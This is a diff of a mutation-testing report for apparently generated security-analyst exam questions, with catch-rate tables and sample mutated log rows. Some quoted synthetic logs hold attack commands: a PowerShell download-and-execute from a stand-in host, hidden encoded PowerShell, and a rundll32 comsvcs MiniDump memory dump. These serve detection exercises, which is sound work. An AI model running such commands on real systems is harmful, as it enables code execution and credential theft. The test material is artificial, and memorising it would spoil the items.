@@ -19,9 +19,9 @@ claim visible (one of twelve spray attempts with a different source IP, a shifte
 on a row whose outcome no answer depends on): the result is still a valid PBQ, so no text-only check can flag it; they
 are counted in the raw rate only.
 
-**Load-bearing: 1982/1992 caught (99.5%).** By kind: key 100.0% (930/930); ip 100.0% (53/53); timestamp 100.0% (26/26); status – (0/0); rule – (0/0); name 100.0% (23/23); line 98.3% (118/120); evidence 97.0% (255/263); fact 100.0% (577/577).
+**Load-bearing: 1984/1994 caught (99.5%).** By kind: key 100.0% (930/930); ip 100.0% (39/39); timestamp 100.0% (26/26); status – (0/0); rule – (0/0); name 100.0% (26/26); line 98.3% (117/119); evidence 97.0% (262/270); fact 100.0% (584/584).
 
-**Raw (all mutants): 3962/5244 caught (75.6%).** By kind: key 100.0% (930/930); ip 52.7% (286/543); timestamp 83.1% (497/598); status 26.7% (24/90); rule 83.3% (75/90); name 47.4% (289/610); line 87.2% (768/881); evidence 55.9% (514/919); fact 99.3% (579/583).
+**Raw (all mutants): 3927/5267 caught (74.6%).** By kind: key 100.0% (930/930); ip 50.4% (282/559); timestamp 75.8% (453/598); status 26.7% (24/90); rule 83.3% (75/90); name 49.7% (303/610); line 85.8% (756/881); evidence 56.4% (518/919); fact 99.3% (586/590).
 
 Cells: raw caught/applied (load-bearing caught/load-bearing).
 
@@ -33,9 +33,9 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | recon-nmap | 30/30 (30/30) | 30/30 | – | – | – | 7/30 | 29/30 (3/3) | 16/30 (9/9) | 29/30 (28/28) |
 | recon-scan | 30/30 (30/30) | 22/30 (5/5) | 30/30 | – | 19/30 | – | 27/30 | 20/30 (14/14) | 30/30 (30/30) |
 | recon-surface | 30/30 (30/30) | 0/30 | – | – | – | 23/30 | 24/30 (1/1) | 17/30 (11/11) | – |
-| win-ps | 30/30 (30/30) | 21/21 (21/21) | 30/30 | – | – | 18/30 | 30/30 (3/3) | 11/30 (4/4) | 30/30 (30/30) |
-| win-service | 30/30 (30/30) | – | 30/30 | – | – | 0/30 | 28/30 | 10/30 (2/2) | 30/30 (30/30) |
-| win-proc | 30/30 (30/30) | – | 0/30 | – | – | 13/30 | 25/30 | 17/30 | – |
+| win-ps | 30/30 (30/30) | 10/30 | 6/30 | – | – | 22/30 | 26/30 (1/1) | 16/30 (6/6) | 30/30 (30/30) |
+| win-service | 30/30 (30/30) | – | 0/30 | – | – | 9/30 (3/3) | 18/30 | 14/30 (6/6) | 30/30 (30/30) |
+| win-proc | 30/30 (30/30) | 7/7 (7/7) | 10/30 | – | – | 14/30 | 27/30 (1/1) | 12/30 (1/1) | 7/7 (7/7) |
 | vuln-triage | 30/30 (30/30) | – | – | – | – | 20/30 | 22/30 (1/1) | 17/30 (10/10) | 30/30 (30/30) |
 | vuln-cvss | 30/30 (30/30) | – | – | – | – | – | 25/30 (8/10) | 22/30 (22/25) | – |
 | vuln-cred | 30/30 (30/30) | – | – | – | – | 0/30 | 22/30 | 16/30 | – |
@@ -96,22 +96,22 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | siem-beacon | evidence | `siem-beacon@8/1/2` | task verdict: evidence A:39 moved to A:37 |
 | siem-beacon | evidence | `siem-beacon@8/4/3` | task src: evidence A:37 moved to A:16 |
 | siem-beacon | fact | `siem-beacon@8/1/3` | walkthrough 1: Apply the rule to Exhibit A: only 192.168.50.97 to 198.51.100.45:443 has 6 or mo => Apply the rule to Exhibit A: only 192.168.50.250 to 198.51.100.45:443 has 6 or m |
-| siem-dns | ip | `siem-dns@8/1/3` | B:4: 2025-09-22T11:43:41+01:00  192.168.50.97   00-1a-2b-cf-75-29  WS-ENG-142  ASSIGN   lease 2h => 2025-09-22T11:43:41+01:00  192.168.50.136   00-1a-2b-cf-75-29  WS-ENG-142  ASSIGN   lease 2h |
-| siem-dns | ip | `siem-dns@8/2/1` | C:4: hashcheck.av-intel.invalid       Endpoint protection file reputation: file hashes as labels              10.40.12.76-10.40.12.180  A => hashcheck.av-intel.invalid       Endpoint protection file r |
-| siem-dns | timestamp | `siem-dns@8/5/1` | A:20: 2025-04-17 12:22:34  10.10.20.60   qz43ssp5opw2i3pm4pisqcxxw5rtqpxlwchvvbfv5kr.acct-box.invalid          TXT   NOERROR => 2025-04-17 18:22:34  10.10.20.60   qz43ssp5opw2i3pm4pisqcxxw5rtqpxlwchvv |
-| siem-dns | name | `siem-dns@8/1/2` | C:4: hashcheck.av-intel.invalid  Endpoint protection file reputation: file hashes as labels              192.168.50.74-192.168.50.170  A => hashcheck.av-intel.invalidx  Endpoint protection file reputa |
-| siem-dns | name | `siem-dns@8/3/2` | A:4: 2025-10-17 11:13:14  172.18.22.121  j4itgc7ewybrvgbjmylh6lkdjcicjdvk.assets-hub.test                                A     NOERROR => 2025-10-17 11:13:14  172.18.22.121  j4itgc7ewybrvgbjmylh6lkdjc |
-| siem-dns | line | `siem-dns@8/1/1` | B:5 replaced by a copy of B:4 |
-| siem-dns | line | `siem-dns@8/1/3` | A:29 replaced by a copy of A:28 |
-| siem-dns | evidence | `siem-dns@8/1/2` | task verdict: evidence A:21 moved to A:38 |
-| siem-dns | evidence | `siem-dns@8/4/3` | task who: evidence B:3 moved to B:4 |
-| siem-dns | fact | `siem-dns@8/7/3` | task verdict reason: 10.20.30.125 sends 11 unique labels of 36 or more characters under update-review => 10.20.30.250 sends 11 unique labels of 36 or more characters under update-review |
-| recon-nmap | name | `recon-nmap@8/1/1` | A:19: web48.corp.example   172.18.22.181  8080/tcp  open      http           Apache Tomcat 10.1.15                                         - => web48.corp.examplex   172.18.22.181  8080/tcp  open      |
-| recon-nmap | name | `recon-nmap@8/1/2` | A:30: sql41.corp.example   192.168.50.138  1433/tcp  open      ms-sql-s       Microsoft SQL Server 2019 15.00.2000                          - => sql41.corp.examplex   192.168.50.138  1433/tcp  open    |
-| recon-nmap | line | `recon-nmap@8/8/3` | A:8 replaced by a copy of A:26 |
-| recon-nmap | evidence | `recon-nmap@8/1/2` | task unapproved: evidence A:32 moved to A:44 |
-| recon-nmap | evidence | `recon-nmap@8/1/3` | task cred: evidence A:45 moved to A:29 |
-| recon-nmap | fact | `recon-nmap@8/8/3` | task unapproved explanation u-10.60.5.192-5432: Unusual, but Exhibit C lists 5432/tcp for 10.60.5.192. => Unusual, but Exhibit C lists 5432/tcp for 10.60.5.64. |
+| siem-dns | ip | `siem-dns@9/1/3` | B:4: 2025-09-22T11:43:41+01:00  192.168.50.97   00-1a-2b-cf-75-29  WS-ENG-142  ASSIGN   lease 2h => 2025-09-22T11:43:41+01:00  192.168.50.136   00-1a-2b-cf-75-29  WS-ENG-142  ASSIGN   lease 2h |
+| siem-dns | ip | `siem-dns@9/2/1` | C:4: hashcheck.av-intel.invalid       Endpoint protection file reputation: file hashes as labels              10.40.12.76-10.40.12.180  A => hashcheck.av-intel.invalid       Endpoint protection file r |
+| siem-dns | timestamp | `siem-dns@9/5/1` | A:20: 2025-04-17 12:22:34  10.10.20.60   qz43ssp5opw2i3pm4pisqcxxw5rtqpxlwchvvbfv5kr.acct-box.invalid          TXT   NOERROR => 2025-04-17 18:22:34  10.10.20.60   qz43ssp5opw2i3pm4pisqcxxw5rtqpxlwchvv |
+| siem-dns | name | `siem-dns@9/1/2` | C:4: hashcheck.av-intel.invalid  Endpoint protection file reputation: file hashes as labels              192.168.50.74-192.168.50.170  A => hashcheck.av-intel.invalidx  Endpoint protection file reputa |
+| siem-dns | name | `siem-dns@9/3/2` | A:4: 2025-10-17 11:13:14  172.18.22.121  j4itgc7ewybrvgbjmylh6lkdjcicjdvk.assets-hub.test                                A     NOERROR => 2025-10-17 11:13:14  172.18.22.121  j4itgc7ewybrvgbjmylh6lkdjc |
+| siem-dns | line | `siem-dns@9/1/1` | B:5 replaced by a copy of B:4 |
+| siem-dns | line | `siem-dns@9/1/3` | A:29 replaced by a copy of A:28 |
+| siem-dns | evidence | `siem-dns@9/1/2` | task verdict: evidence A:21 moved to A:38 |
+| siem-dns | evidence | `siem-dns@9/4/3` | task who: evidence B:3 moved to B:4 |
+| siem-dns | fact | `siem-dns@9/7/3` | task verdict reason: 10.20.30.125 sends 11 unique labels of 36 or more characters under update-review => 10.20.30.250 sends 11 unique labels of 36 or more characters under update-review |
+| recon-nmap | name | `recon-nmap@9/1/1` | A:19: web48.corp.example   172.18.22.181  8080/tcp  open      http           Apache Tomcat 10.1.15                                         - => web48.corp.examplex   172.18.22.181  8080/tcp  open      |
+| recon-nmap | name | `recon-nmap@9/1/2` | A:30: sql41.corp.example   192.168.50.138  1433/tcp  open      ms-sql-s       Microsoft SQL Server 2019 15.00.2000                          - => sql41.corp.examplex   192.168.50.138  1433/tcp  open    |
+| recon-nmap | line | `recon-nmap@9/8/3` | A:8 replaced by a copy of A:26 |
+| recon-nmap | evidence | `recon-nmap@9/1/2` | task unapproved: evidence A:32 moved to A:44 |
+| recon-nmap | evidence | `recon-nmap@9/1/3` | task cred: evidence A:45 moved to A:29 |
+| recon-nmap | fact | `recon-nmap@9/8/3` | task unapproved explanation u-10.60.5.192-5432: Unusual, but Exhibit C lists 5432/tcp for 10.60.5.192. => Unusual, but Exhibit C lists 5432/tcp for 10.60.5.64. |
 | recon-scan | ip | `recon-scan@7/1/3` | A:38: May 19 13:07:14 fw-core kernel: DROP: IN=eth1 OUT=eth1 SRC=172.18.22.138 DST=172.18.22.179 LEN=60 TTL=64 PROTO=TCP SPT=56880 DPT=53 SYN => May 19 13:07:14 fw-core kernel: DROP: IN=eth1 OUT=eth1  |
 | recon-scan | ip | `recon-scan@7/2/3` | A:7: Jul  2 13:11:08 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=10.40.12.42 DST=10.40.112.237 LEN=60 TTL=128 PROTO=TCP SPT=51527 DPT=443 SYN => Jul  2 13:11:08 fw-core kernel: ACCEPT: IN=eth1 OUT=et |
 | recon-scan | rule | `recon-scan@7/1/3` | A:15: May 19 13:05:39 fw-core kernel: ACCEPT: IN=eth1 OUT=eth2 SRC=172.18.22.206 DST=172.18.122.245 LEN=60 TTL=128 PROTO=TCP SPT=54357 DPT=9102 SYN => May 19 13:05:39 fw-core kernel: DROP: IN=eth1 OUT |
@@ -128,24 +128,32 @@ Cells: raw caught/applied (load-bearing caught/load-bearing).
 | recon-surface | line | `recon-surface@8/2/2` | A:3 replaced by a copy of A:17 |
 | recon-surface | evidence | `recon-surface@8/1/2` | task takeover: evidence A:37 moved to A:38 |
 | recon-surface | evidence | `recon-surface@8/1/3` | task sources: evidence A:8 moved to A:28 |
-| win-ps | name | `win-ps@4/1/3` | A:11: 2025-11-07T10:02:16Z       WS-FIN-070  PowerShell  4104     rosa.haddad   ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://assets-relay.test/s.ps1') => 2025-11-07T10:02:16Z     |
-| win-ps | name | `win-ps@4/2/1` | A:7: 2025-02-13 13:31:53  WS-HR-014  Security    4688     yusuf.kowalski  New process: powershell.exe \| Parent: WINWORD.EXE \| Cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA |
-| win-ps | evidence | `win-ps@4/1/2` | task exec: evidence A:11 moved to A:23 |
-| win-ps | evidence | `win-ps@4/2/1` | task persist: evidence A:10 moved to A:6 |
-| win-service | name | `win-service@8/1/1` | B:8: 2025-12-15 11:51:22  4697     Service installed: PrintAgent \| File: C:\Users\Public\Libraries\printagent.exe \| Subject: priya.ibrahim => 2025-12-15 11:51:22  4697     Service installed: PrintAg |
-| win-service | name | `win-service@8/1/2` | A:9: ScanAssist   Auto       LocalSystem             Scan Assist Inc.       C:\Program Files\Scan Assist\Agent Core\scanagent.exe => ScanAssist   Auto       LocalSystem             Scan Assist Inc.    |
-| win-service | line | `win-service@8/6/1` | B:7 replaced by a copy of B:6 |
-| win-service | line | `win-service@8/8/1` | B:6 replaced by a copy of B:5 |
-| win-service | evidence | `win-service@8/1/2` | task service: evidence A:6 moved to A:7 |
-| win-service | evidence | `win-service@8/1/3` | task benign: evidence A:6 moved to A:5 |
-| win-proc | timestamp | `win-proc@5/1/1` | A:4: 600   2760  IIS APPPOOL\Portal  2025-02-11T12:39:37Z  C:\Windows\System32\cmd.exe                                cmd.exe /c whoami & net localgroup administrators => 600   2760  IIS APPPOOL\Porta |
-| win-proc | timestamp | `win-proc@5/1/2` | A:4: 440   5424  NETWORK SERVICE     2025-02-03T12:39:43Z  C:\Windows\System32\svchost.exe                               svchost.exe -k NetworkService -p => 440   5424  NETWORK SERVICE     2025-02-03T |
-| win-proc | name | `win-proc@5/2/1` | A:17: 7851  3606  nadia.duarte        2025-09-02T12:33:00Z  C:\Windows\System32\taskhostw.exe                          taskhostw.exe => 7851  3606  nadia.duartex        2025-09-02T12:33:00Z  C:\Window |
-| win-proc | name | `win-proc@5/2/2` | A:17: 7292  8423  SYSTEM              2025-08-31T14:34:00Z  C:\Windows\System32\winlogon.exe                              winlogon.exe => 7292  8423  SYSTEM              2025-08-31T14:34:00Z  C:\Windo |
-| win-proc | line | `win-proc@5/2/1` | A:16 replaced by a copy of A:7 |
-| win-proc | line | `win-proc@5/2/2` | A:10 replaced by a copy of A:7 |
-| win-proc | evidence | `win-proc@5/1/2` | task process: evidence A:5 moved to A:16 |
-| win-proc | evidence | `win-proc@5/3/1` | task technique: evidence A:7 moved to A:17 |
+| win-ps | ip | `win-ps@5/1/1` | B:6: 2025-05-01T11:41:30Z client=172.20.4.108 user=yusuf.ferreira GET http://acct-desk.invalid/s.ps1 status=200 bytes=3401 ua="Mozilla/5.0 (Windows NT; Windows NT 10.0) WindowsPowerShell/5.1" => 2025- |
+| win-ps | ip | `win-ps@5/2/1` | B:6: 2025-08-14T12:05:39Z client=172.20.4.44 user=jonas.novak GET http://media-center.invalid/s.ps1 status=200 bytes=3869 ua="Mozilla/5.0 (Windows NT; Windows NT 10.0) WindowsPowerShell/5.1" => 2025-0 |
+| win-ps | timestamp | `win-ps@5/1/1` | A:12: 2025-05-01 11:41:28  WS-SAL-053  Security    4688     yusuf.ferreira  New process: powershell.exe \| Parent: WINWORD.EXE \| Cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAG |
+| win-ps | timestamp | `win-ps@5/1/2` | A:23: 2025-01-13 13:37:26  SRV-FS-04   Security    4624     svc_backup    Logon type 3 \| Source: SRV-BKP-01 => 2025-01-13 21:37:26  SRV-FS-04   Security    4624     svc_backup    Logon type 3 \| Sour |
+| win-ps | name | `win-ps@5/2/1` | B:6: 2025-08-14T12:05:39Z client=172.20.4.44 user=jonas.novak GET http://media-center.invalid/s.ps1 status=200 bytes=3869 ua="Mozilla/5.0 (Windows NT; Windows NT 10.0) WindowsPowerShell/5.1" => 2025-0 |
+| win-ps | name | `win-ps@5/5/1` | B:5: 2025-10-24T08:13:15Z client=172.18.22.68 user=ben.mensah GET http://sync-desk.invalid/s.ps1 status=200 bytes=3417 ua="Mozilla/5.0 (Windows NT; Windows NT 10.0) WindowsPowerShell/5.1" => 2025-10-2 |
+| win-ps | line | `win-ps@5/2/2` | A:22 replaced by a copy of A:28 |
+| win-ps | line | `win-ps@5/6/2` | A:26 replaced by a copy of A:10 |
+| win-ps | evidence | `win-ps@5/1/1` | task ioc: evidence B:6 moved to B:1 |
+| win-ps | evidence | `win-ps@5/1/3` | task account: evidence A:49 moved to A:28 |
+| win-service | timestamp | `win-service@9/1/1` | B:17: 2025-06-23 08:30:22  4697     Service installed: DataBridge \| File: C:\ProgramData\SyncCache\databridge.exe \| Subject: priya.ibrahim => 2025-06-23 14:30:22  4697     Service installed: DataBri |
+| win-service | timestamp | `win-service@9/1/2` | C:40: 2025-10-01 12:04:07  4697     Service installed: TelHost \| File: C:\Users\Public\Libraries\telhost.exe \| Subject: yusuf.ferreira => 2025-10-01 20:04:07  4697     Service installed: TelHost \|  |
+| win-service | name | `win-service@9/1/1` | A:7: ScanAssist     Scan Assist Service                        Auto       LocalSystem             Scan Assist Inc.       C:\Program Files\Scan Assist\Agent Core\scanagent.exe => ScanAssist     Scan As |
+| win-service | name | `win-service@9/1/2` | A:9: PayrollBridge  Payroll Bridge                             Auto       .\svc_payroll           (unsigned)             D:\Apps\PayrollBridge\bridge.exe => PayrollBridge  Payroll Bridge               |
+| win-service | line | `win-service@9/1/2` | A:5 replaced by a copy of A:11 |
+| win-service | line | `win-service@9/1/3` | A:8 replaced by a copy of A:18 |
+| win-service | evidence | `win-service@9/1/2` | task verdict: evidence A:12 moved to A:15 |
+| win-service | evidence | `win-service@9/2/1` | task installer: evidence C:3 moved to C:4 |
+| win-proc | timestamp | `win-proc@6/1/1` | A:8: 2311  9171  tariq.nguyen        2025-02-19T15:32:29Z  C:\Windows\System32\rundll32.exe                                                rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 6818 C |
+| win-proc | timestamp | `win-proc@6/1/3` | B:12: 2025-05-26T10:07:19Z SRV-IIS-06 FileCreate pid=7958 file=C:\Dumps\ls.dmp size=63MB => 2025-05-26T15:07:19Z SRV-IIS-06 FileCreate pid=7958 file=C:\Dumps\ls.dmp size=63MB |
+| win-proc | name | `win-proc@6/1/2` | C:5: 2025-09-26T12:29:50Z SRV-APP-11 ALERT "Shell spawned by web server" pid=9171 image=cmd.exe severity=high => 2025-09-26T12:29:50Z SRV-APP-18 ALERT "Shell spawned by web server" pid=9171 image=cmd. |
+| win-proc | name | `win-proc@6/2/2` | C:8: 2025-02-19T10:08:21Z SRV-PORTAL-02 ALERT "Process memory dump" pid=8423 image=rundll32.exe severity=medium => 2025-02-19T10:08:21Z SRV-PORTAL-09 ALERT "Process memory dump" pid=8423 image=rundll3 |
+| win-proc | line | `win-proc@6/2/1` | A:8 replaced by a copy of A:23 |
+| win-proc | line | `win-proc@6/3/2` | B:6 replaced by a copy of B:5 |
+| win-proc | evidence | `win-proc@6/1/2` | task verdict: evidence A:43 moved to A:36 |
+| win-proc | evidence | `win-proc@6/1/3` | task next: evidence A:52 moved to A:33 |
 | vuln-triage | name | `vuln-triage@5/1/1` | A:6: F-04  SRV-API-12  Outdated Apache httpd (version banner)     CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L  7.3    Version banner  Yes => F-04  SRV-API-19  Outdated Apache httpd (version banner)   |
 | vuln-triage | name | `vuln-triage@5/2/3` | A:8: F-06  SRV-BLD-18   Weak TLS protocol versions enabled              Nessus   CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:L/I:N/A:N  3.7    Remote check    Yes => F-06  SRV-BLD-25   Weak TLS protocol versio |
 | vuln-triage | line | `vuln-triage@5/2/1` | C:10 replaced by a copy of C:6 |
